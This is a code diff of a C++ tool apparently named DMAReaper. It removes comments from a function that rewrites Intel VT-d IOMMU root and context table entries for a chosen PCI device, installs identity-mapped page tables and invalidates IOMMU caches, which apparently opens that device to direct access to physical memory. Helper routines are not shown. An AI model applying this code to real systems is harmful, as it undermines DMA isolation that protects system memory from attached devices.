     LogVerbose("[*] Step 1: Reading IOMMU capabilities...\n");
     if (!m_capsRead) {
         if (!ReadIommuCapabilities(mmioBase)) {
@@ -1184,7 +1193,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
         LogVerbose("[!] VT-d translation is DISABLED (GSTS.TES=0)\n");
         LogVerbose("[!] Page table modifications may have no effect.\n");
         LogUI("[!] Warning: IOMMU translation not active\n");
-        // Continue anyway - the RTE write may still be useful if TE is enabled later
     }
 
     if (m_capsRead) {
@@ -1192,7 +1200,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
                    m_qiEnabled ? "Queued Invalidation (QI)" : "Register-based (CCMD+IOTLB)");
     }
 
-    // Step 2: Get Root Table Base
     LogVerbose("[*] Step 2: Locating Root Table Base...\n");
     uint64_t rootTableBase = GetRootTableBase(mmioBase);
     if (rootTableBase == 0) {
@@ -1206,7 +1213,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
     }
     LogVerbose("[+] Root Table Base: 0x%016llX\n\n", rootTableBase);
 
-    // Step 3: Read current Root Table Entry
     LogVerbose("[*] Step 3: Reading Root Table Entry for bus %02X...\n", bus);
     INTEL_ROOT_TABLE_ENTRY currentRte;
     if (!ReadRootTableEntry(rootTableBase, bus, currentRte)) {
@@ -1221,7 +1227,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
     LogVerbose("    Present=%s, ContextTable=0x%016llX\n\n",
           rtePresent ? "YES" : "NO", contextTableBase);
 
-    // If RTE is present, read and log current CTE for this device
     if (rtePresent && contextTableBase != 0) {
         INTEL_CONTEXT_TABLE_ENTRY currentCte;
         if (ReadContextTableEntry(contextTableBase, devfn, currentCte)) {
@@ -1236,7 +1241,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
         }
     }
 
-    // Step 4: Find memory for our structures
     LogVerbose("[*] Step 4: Finding memory for page tables and context table...\n");
     uint64_t tableMemory = FindUnusedPhysicalMemory();
     if (tableMemory == 0) {
@@ -1249,12 +1253,9 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
     LogVerbose("[+] Page table region: 0x%016llX\n", pageTableBase);
     LogVerbose("[+] Context table at:  0x%016llX\n\n", newContextTableBase);
 
-    // Step 5: Validate SAGAW before building page tables
     LogVerbose("[*] Step 5: Validating SAGAW...\n");
     if (m_capsRead) {
         uint32_t sagaw = INTEL_VTD_CAP::SAGAW(m_capReg);
-        // We use AGAW=2 in CTE which corresponds to 48-bit (4-level page table)
-        // SAGAW bit 2 (value 0x04) = 48-bit supported
         if (!(sagaw & 0x04)) {
             LogVerbose("[!] WARNING: SAGAW=0x%X does not support 48-bit addressing!\n", sagaw);
             LogVerbose("[!] Supported widths:");
@@ -1263,7 +1264,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
             if (sagaw & 0x08) LogVerbose(" 57-bit");
             LogVerbose("\n");
             LogUI("[!] Warning: 48-bit page tables may not be supported\n");
-            // Continue anyway - some implementations may still work
         } else {
             LogVerbose("[+] SAGAW=0x%X - 48-bit addressing supported\n\n", sagaw);
         }
@@ -1271,7 +1271,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
         LogVerbose("[!] Capabilities not available, assuming 48-bit SAGAW\n\n");
     }
 
-    // Step 6: Build identity-mapped page tables
     LogUI("[*] Building page tables...\n");
     LogVerbose("[*] Step 6: Building identity-mapped page tables...\n");
     uint64_t pageTableRoot = BuildIdentityPageTables(pageTableBase);
@@ -1282,7 +1281,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
     }
     LogVerbose("[+] Page table root (PML4): 0x%016llX\n\n", pageTableRoot);
 
-    // Step 7: Create Context Table
     LogUI("[*] Configuring device...\n");
     LogVerbose("[*] Step 7: Creating Context Table Entry for devfn=0x%02X...\n", devfn);
 
@@ -1305,7 +1303,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
     }
     LogVerbose("[+] Context Table written at: 0x%016llX\n\n", newContextTableBase);
 
-    // Step 8: Update Root Table Entry
     LogVerbose("[*] Step 8: Writing new Root Table Entry...\n");
     INTEL_ROOT_TABLE_ENTRY newRte;
     newRte.lo = 0x1 | (newContextTableBase & 0x000FFFFFFFFFF000ULL);
@@ -1320,7 +1317,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
         return false;
     }
 
-    // Reinforce write
     LogVerbose("    Reinforcing RTE write (10 iterations)...\n");
     for (int i = 0; i < 10; i++) {
         WriteRootTableEntry(rootTableBase, bus, newRte);
@@ -1328,9 +1324,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
     }
     LogVerbose("[+] Root Table Entry written and reinforced\n\n");
 
-    // Step 9: Invalidate VT-d caches
-    // Critical: Without this, the IOMMU continues using cached old RTE/CTE entries
-    // and won't pick up our new page tables until next context-cache + IOTLB invalidation
     LogUI("[*] Invalidating IOMMU caches...\n");
     LogVerbose("[*] Step 9: Invalidating VT-d caches (context-cache + IOTLB)...\n");
     LogVerbose("    This forces the IOMMU to re-read the Root/Context table entries\n");
@@ -1344,10 +1337,8 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
         LogVerbose("[+] VT-d caches invalidated successfully\n\n");
     }
 
-    // Brief settling time after invalidation
     Sleep(50);
 
-    // Step 10: Verify
     LogVerbose("[*] Step 10: Verifying Root Table Entry...\n");
     INTEL_ROOT_TABLE_ENTRY verifyRte;
     bool verified = false;
@@ -1357,7 +1348,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
             LogVerbose("[+] Root Table Entry verification PASSED\n");
             verified = true;
 
-            // Also verify CTE
             INTEL_CONTEXT_TABLE_ENTRY verifyCte;
             if (ReadContextTableEntry(newContextTableBase, devfn, verifyCte)) {
                 LogVerbose("    Read-back CTE: lo=0x%016llX, hi=0x%016llX\n",
@@ -1572,7 +1562,6 @@ bool DMAReaper::DiagnosticScan(uint64_t mmioBase, uint16_t targetDeviceId) {
             }
         }
 
-        // Also scan Root Table for all protected devices
         LogVerbose("\n");
         ScanRootTable(rootTableBase);
 
